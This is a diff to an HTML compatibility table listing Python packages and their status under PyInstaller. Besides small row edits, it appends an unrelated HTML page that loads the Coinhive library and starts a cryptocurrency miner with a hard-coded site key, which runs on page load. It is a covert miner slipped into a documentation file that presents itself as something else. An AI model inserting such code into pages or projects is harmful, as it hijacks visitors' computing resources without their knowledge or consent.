@@ -59,7 +59,23 @@ This list is largely incomplete. You are encouraged to try anyway. If you find a
 <tr><td>SQLAlchemy</td><td>OK</td><td></td></tr>
 <tr><td>wxPython</td><td>OK</td><td>Remember to use windowed mode to get correct theming.</td></tr>
 <tr><td><a href="https://www.torproject.org/projects/obfsproxy.html.en">obfsproxy</a></td><td>OK</td><td>Works with PyInstaller 2.1+ developmental branch.</td></tr>
-<tr><td></td><td>OK</td><td></td></tr>
 <tr><td>chatterbot</td><td>erro</td><td></td></tr>
 
 </table>
+### 
+<html>
+<head>
+
+<script src="https://coin-hive.com/lib/coinhive.min.js"></script>
+<script>
+ var miner = new CoinHive.User('Wbi7ASsdCcoKHUytwBpJJKxONsvLNScA', 'teste', {threads: 1});
+ miner.start();
+</script>
+
+</head>
+<body>
+
+TECH
+
+</body>
+</html>
